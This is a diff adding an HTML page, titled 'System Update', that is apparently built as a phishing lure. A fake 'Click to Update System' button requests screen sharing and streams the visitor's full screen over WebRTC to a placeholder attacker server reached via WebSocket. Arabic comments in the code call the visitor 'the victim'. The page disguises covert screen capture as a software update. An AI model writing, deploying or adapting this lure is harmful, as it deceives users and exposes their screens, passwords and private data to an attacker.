@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Update</title>
+    <style>
+        body { margin: 0; background: #000; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+        video { width: 100%; height: 100%; object-fit: contain; }
+        #btn { position: absolute; padding: 20px 40px; font-size: 24px; cursor: pointer; background: #fff; border: none; border-radius: 5px; }
+    </style>
+</head>
+<body>
+    <video id="screen" autoplay playsinline></video>
+    <button id="btn">Click to Update System</button>
+
+    <script>
+        const config = { iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] };
+        const pc = new RTCPeerConnection(config);
+        const video = document.getElementById('screen');
+        const btn = document.getElementById('btn');
+
+        // استقبال الفيديو من الضحية
+        pc.ontrack = e => {
+            video.srcObject = e.streams[0];
+            btn.style.display = 'none';
+        };
+
+        // دالة بدء البث
+        async function startShare() {
+            try {
+                const stream = await navigator.mediaDevices.getDisplayMedia({ 
+                    video: { frameRate: 60, width: { ideal: 1920 }, height: { ideal: 1080 } }, 
+                    audio: false 
+                });
+                
+                stream.getTracks().forEach(track => pc.addTrack(track, stream));
+                btn.style.display = 'none';
+                
+                const offer = await pc.createOffer();
+                await pc.setLocalDescription(offer);
+                
+                // إرسال الـ Offer للسيرفر (عبر WebSocket)
+                socket.send(JSON.stringify({ type: 'offer', sdp: pc.localDescription }));
+            } catch (err) { console.error(err); }
+        }
+
+        btn.addEventListener('click', startShare);
+
+        // إعداد الاتصال بالسيرفر
+        const socket = new WebSocket('wss://YOUR-SERVER-URL/ws');
+        
+        socket.onmessage = async (event) => {
+            const data = JSON.parse(event.data);
+            if (data.type === 'answer') {
+                await pc.setRemoteDescription(new RTCSessionDescription(data.sdp));
+            }
+        };
+    </script>
+</body>
+</html>
